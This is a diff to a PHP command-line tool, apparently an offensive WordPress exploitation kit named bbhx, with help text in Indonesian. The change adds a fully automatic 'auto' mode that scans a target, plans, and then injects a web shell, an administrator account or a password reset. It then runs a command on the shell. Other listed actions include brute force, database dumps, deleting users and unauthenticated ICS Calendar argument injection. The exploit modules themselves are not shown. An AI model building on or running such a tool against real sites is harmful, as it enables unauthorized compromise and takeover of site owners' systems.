@@ -15,7 +15,7 @@
  */
 
 // ------------------------------------------------------------------ globals
-define('BBHX_VERSION', '3.3.0');
+define('BBHX_VERSION', '3.4.0');
 
 $G = [
     'color' => true,
@@ -40,6 +40,7 @@ require __DIR__ . '/lib/mod-gravityforms.php';
 require __DIR__ . '/lib/mod-wprocket.php';
 require __DIR__ . '/lib/mod-locateandfilter.php';
 require __DIR__ . '/lib/mod-icscalendar.php';
+require __DIR__ . '/lib/auto.php';
 require __DIR__ . '/lib/mod-wp2shell.php';
 require __DIR__ . '/lib/login.php';
 require __DIR__ . '/lib/acquire.php';
@@ -79,7 +80,9 @@ function usage() {
     upgrade   Upgrade shell lama di target jadi shell v4 (kunci baru)
     ics       ICS Calendar <= 12.3.2 unauth AJAX args injection (SSRF/feed + opsi)
               [--page PATH] [--args-key HEX] [--view V] [--title T] [--ics-url URL] [--overwrite]
-    exploit   scan + shell sekaligus (auto)
+    auto      FULL AUTO: scan -> plan -> inject (shell/admin/reset/info) -> info -> cmd -> laporan
+              [--only a,b] [--skip a,b] [--dry-run] [--auto-cmd CMD]
+    exploit   alias dari auto (scan + inject sekaligus)
     selftest  Tes internal tool
 
   Options:
@@ -130,6 +133,10 @@ function usage() {
         --view V          action ics: view calendar yang di-inject (default month)
         --ics-url URL     action ics: feed ICS external yang di-inject sbg url (SSRF/konten)
         --overwrite       action ics: demo timpa opsi r34ics_ajax_args_<args-key> (print+ajax_key)
+        --only a,b        action auto/exploit: cuma vektor slug ini (mis. locateandfilter,ics-calendar,wp2shell)
+        --skip a,b        action auto/exploit: lewati vektor slug ini (mis. gravityforms,wp-rocket)
+        --dry-run         action auto/exploit: scan + plan doang, gak inject
+        --auto-cmd CMD    action auto/exploit: command yang dijalanin setelah shell dapat (default whoami)
         --json            output JSON
         --no-color        tanpa warna
         --debug           log debug
@@ -151,6 +158,9 @@ function usage() {
     php bbhx.php -u http://site.com wpconfig --set WP_DEBUG=false
     php bbhx.php -u http://site.com wpcli --cmd "plugin list"
     php bbhx.php -u http://site.com upgrade
+    php bbhx.php -u http://site.com auto
+    php bbhx.php -u http://site.com auto --dry-run
+    php bbhx.php -u http://site.com auto --only locateandfilter --auto-cmd "id"
     php bbhx.php -u http://site.com exploit -U admin -P admin123
 
 TXT;
@@ -172,10 +182,11 @@ function parse_args(array $argv) {
         'pe_max' => 150000, 'pe_conc' => 40, 'pe_time' => 180, 'pe_alt' => false,
         'ap_url' => null, 'wpr_url' => null,
         'args_key' => null, 'ics_url' => null, 'ics_overwrite' => false, 'page' => null, 'view' => null,
+        'only' => null, 'skip' => null, 'auto_cmd' => null, 'dry_run' => false,
     ];
     $actions = ['scan', 'vuln', 'enum', 'brute', 'shell', 'cmd', 'panel', 'info', 'ls', 'pull', 'push', 'sql', 'dump',
         'wpadmin', 'wpusers', 'wpuserdel', 'wpplugins', 'wpplugin', 'wpthemes', 'wpposts', 'wppost', 'wpconfig', 'wpcli',
-        'upgrade', 'ics', 'exploit', 'selftest'];
+        'upgrade', 'ics', 'auto', 'exploit', 'selftest'];
     $i = 1; $n = count($argv);
     while ($i < $n) {
         $a = $argv[$i];
@@ -225,6 +236,10 @@ function parse_args(array $argv) {
         elseif ($a === '--view') { $opts['view'] = (string) ($argv[++$i] ?? ''); }
         elseif ($a === '--ics-url') { $opts['ics_url'] = (string) ($argv[++$i] ?? ''); }
         elseif ($a === '--overwrite') { $opts['ics_overwrite'] = true; }
+        elseif ($a === '--only') { $opts['only'] = (string) ($argv[++$i] ?? ''); }
+        elseif ($a === '--skip') { $opts['skip'] = (string) ($argv[++$i] ?? ''); }
+        elseif ($a === '--auto-cmd') { $opts['auto_cmd'] = (string) ($argv[++$i] ?? ''); }
+        elseif ($a === '--dry-run') { $opts['dry_run'] = true; }
         elseif ($a === '--json') { $opts['json'] = true; }
         elseif ($a === '--no-color') { $opts['color'] = false; }
         elseif ($a === '--debug') { $opts['debug'] = true; }
@@ -282,6 +297,7 @@ try {
         case 'wpcli':    cmd_wpcli($h, $opts); break;
         case 'upgrade':  cmd_upgrade($h, $opts); break;
         case 'ics':      cmd_ics($h, $opts); break;
+        case 'auto':     cmd_auto($h, $opts); break;
         case 'exploit':  cmd_exploit($h, $opts); break;
         case 'selftest': cmd_selftest(); break;
         default: usage(); exit(1);
